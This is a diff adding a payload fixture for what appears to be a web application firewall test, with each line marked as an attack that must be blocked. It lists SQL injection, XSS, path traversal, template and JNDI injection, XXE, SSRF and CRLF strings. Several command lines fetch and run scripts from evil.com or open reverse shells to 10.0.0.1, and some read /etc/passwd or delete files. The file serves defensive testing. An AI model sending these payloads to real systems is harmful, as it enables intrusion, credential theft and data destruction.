@@ -1,0 +1,164 @@
+# Attack payloads. Each line is submitted as a query parameter value; every one must be
+# blocked by a single request (score >= block threshold). Format: category<TAB>payload
+sqli	' OR '1'='1
+sqli	' OR 1=1--
+sqli	' or 1=1#
+sqli	admin'--
+sqli	admin' #
+sqli	admin'/*
+sqli	" OR ""="
+sqli	" or 1=1--
+sqli	') OR ('1'='1
+sqli	')) OR 1=1--
+sqli	1 OR 1=1
+sqli	1' AND 1=1--
+sqli	1 AND 1=2
+sqli	1' AND '1'='2
+sqli	-1 UNION SELECT 1,2,3--
+sqli	1' UNION SELECT username, password FROM users--
+sqli	1 UNION ALL SELECT NULL,NULL,NULL--
+sqli	' UNION SELECT @@version--
+sqli	1' ORDER BY 3--+
+sqli	1 ORDER BY 10
+sqli	1' GROUP BY 1,2--
+sqli	1 AND SLEEP(5)
+sqli	1' AND SLEEP(5)#
+sqli	1' AND (SELECT 1 FROM (SELECT(SLEEP(5)))a)--
+sqli	1;WAITFOR DELAY '0:0:5'--
+sqli	'; WAITFOR DELAY '00:00:05'--
+sqli	1 AND BENCHMARK(5000000,MD5(1))
+sqli	1' || pg_sleep(5)--
+sqli	1;SELECT pg_sleep(5)
+sqli	1; DROP TABLE users--
+sqli	'; DROP TABLE users; --
+sqli	1'; EXEC xp_cmdshell('dir')--
+sqli	1' AND extractvalue(1,concat(0x7e,version()))--
+sqli	1 AND updatexml(1,concat(0x7e,(SELECT user())),1)
+sqli	1' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1),1,1))>64--
+sqli	1 AND (SELECT COUNT(*) FROM information_schema.tables)>0
+sqli	' UNION SELECT table_name FROM information_schema.tables--
+sqli	1' UNION SELECT LOAD_FILE('/etc/passwd')--
+sqli	1' INTO OUTFILE '/var/www/html/shell.php'--
+sqli	1/**/UNION/**/SELECT/**/1,2,3
+sqli	1 /*!50000UNION*/ /*!50000SELECT*/ 1,2
+sqli	1 UnIoN SeLeCt 1,2
+sqli	1%27%20OR%20%271%27%3D%271
+sqli	%2527%2520OR%25201%253D1--
+sqli	' AND 1=CONVERT(int,@@version)--
+sqli	' OR 'x'='x
+sqli	x' AND email IS NULL; --
+sqli	%' AND 2>1 AND '%'='
+sqli	1 RLIKE (SELECT (CASE WHEN (1=1) THEN 1 ELSE 0x28 END))
+sqli	' OR username LIKE '%admin%
+sqli	1' HAVING 1=1--
+sqli	-1' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--
+sqli	1 and 1=1
+sqli	' or true--
+sqli	1' or '1'='1' limit 1 -- -
+sqli	'||(SELECT version())||'
+sqli	1*(SELECT 1 FROM dual)
+xss	<script>alert(1)</script>
+xss	<ScRiPt>alert(document.cookie)</sCrIpT>
+xss	<script src=//evil.com/x.js></script>
+xss	<img src=x onerror=alert(1)>
+xss	<img/src/onerror=alert(1)>
+xss	<svg onload=alert(1)>
+xss	<svg/onload=alert`1`>
+xss	"><script>alert(1)</script>
+xss	'><img src=x onerror=prompt(1)>
+xss	<body onload=alert('xss')>
+xss	<iframe src="javascript:alert(1)"></iframe>
+xss	<a href="javascript:alert(1)">click</a>
+xss	<a href="jav&#x09;ascript:alert(1)">x</a>
+xss	javascript:alert(document.domain)
+xss	JaVaScRiPt:eval(atob('YWxlcnQoMSk='))
+xss	<details open ontoggle=alert(1)>
+xss	<input autofocus onfocus=alert(1)>
+xss	<video><source onerror="alert(1)">
+xss	<marquee onstart=alert(1)>
+xss	" onmouseover="alert(1)
+xss	' autofocus onfocus=alert(1) x='
+xss	";alert(1);//
+xss	'-alert(1)-'
+xss	'+alert(document.domain)+'
+xss	</script><script>alert(1)</script>
+xss	<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>
+xss	data:text/html,<script>alert(1)</script>
+xss	<embed src="javascript:alert(1)">
+xss	<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>
+xss	%3Cscript%3Ealert(1)%3C%2Fscript%3E
+xss	&lt;script&gt;alert(1)&lt;/script&gt;
+xss	<scr<script>ipt>alert(1)</script>
+xss	{{constructor.constructor('alert(1)')()}}
+xss	<base href="//evil.com/">
+xss	<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+xss	<div style="background:url(javascript:alert(1))">
+xss	<script>alert(1)</script>
+xss	＜script＞alert(1)＜/script＞
+traversal	../../../../etc/passwd
+traversal	..\..\..\windows\win.ini
+traversal	....//....//....//etc/passwd
+traversal	..%2f..%2f..%2fetc%2fpasswd
+traversal	%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+traversal	..%252f..%252f..%252fetc%252fpasswd
+traversal	/etc/passwd
+traversal	/proc/self/environ
+traversal	php://filter/convert.base64-encode/resource=index.php
+traversal	php://input
+traversal	phar://uploads/avatar.jpg/test.txt
+traversal	expect://id
+traversal	data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==
+traversal	file:///etc/passwd
+traversal	zip://uploads/file.zip#shell.php
+traversal	../../../../../../var/www/html/wp-config.php
+traversal	..\..\..\..\inetpub\wwwroot\web.config
+command	; cat /etc/passwd
+command	| cat /etc/passwd
+command	127.0.0.1; ls -la
+command	127.0.0.1;id
+command	127.0.0.1 && whoami
+command	x|whoami
+command	`id`
+command	$(whoami)
+command	$(cat /etc/passwd)
+command	;wget http://evil.com/x.sh -O /tmp/x.sh
+command	; curl http://evil.com/s | sh
+command	| nc -e /bin/sh 10.0.0.1 4444
+command	bash -i >& /dev/tcp/10.0.0.1/8080 0>&1
+command	;cat${IFS}/etc/passwd
+command	;{cat,/etc/passwd}
+command	() { :; }; /bin/bash -c 'id'
+command	& ping -n 10 127.0.0.1 &
+command	| powershell -enc SQBFAFgA
+command	;rm -rf /tmp/*
+command	%0aid
+command	127.0.0.1%0Acat%20/etc/passwd
+code	<?php system($_GET['c']); ?>
+code	<?= `id` ?>
+code	eval(base64_decode('c3lzdGVtKCdpZCcpOw=='))
+code	system('id');
+code	phpinfo();
+code	assert($_POST['x'])
+code	O:8:"stdClass":1:{s:4:"test";s:3:"abc";}
+code	a:1:{i:0;O:10:"Monolog\Handler":0:{}}
+code	${jndi:ldap://evil.com/a}
+code	${${lower:j}ndi:${lower:l}dap://evil.com/a}
+code	${${::-j}${::-n}${::-d}${::-i}:${::-r}${::-m}${::-i}://evil.com/a}
+code	{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+code	{{['id']|filter('system')}}
+code	{{''.__class__.__mro__[2].__subclasses__()}}
+code	{php}echo `id`;{/php}
+code	%{(#_memberAccess['allowStaticMethodAccess']=true)}
+code	${T(java.lang.Runtime).getRuntime().exec('id')}
+code	<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>
+code	<!DOCTYPE r [<!ENTITY % ext SYSTEM "http://evil.com/x.dtd"> %ext;]>
+ssrf	http://169.254.169.254/latest/meta-data/iam/security-credentials/
+ssrf	http://metadata.google.internal/computeMetadata/v1/
+ssrf	gopher://127.0.0.1:6379/_FLUSHALL
+ssrf	dict://127.0.0.1:11211/stats
+ssrf	http://2130706433/admin
+ssrf	http://0x7f000001/
+ssrf	http://[fd00:ec2::254]/latest/meta-data/
+crlf	%0d%0aSet-Cookie:%20session=hijacked
+crlf	/redirect%0d%0aLocation:%20http://evil.com
+crlf	foo%0d%0a%0d%0a<script>alert(1)</script>
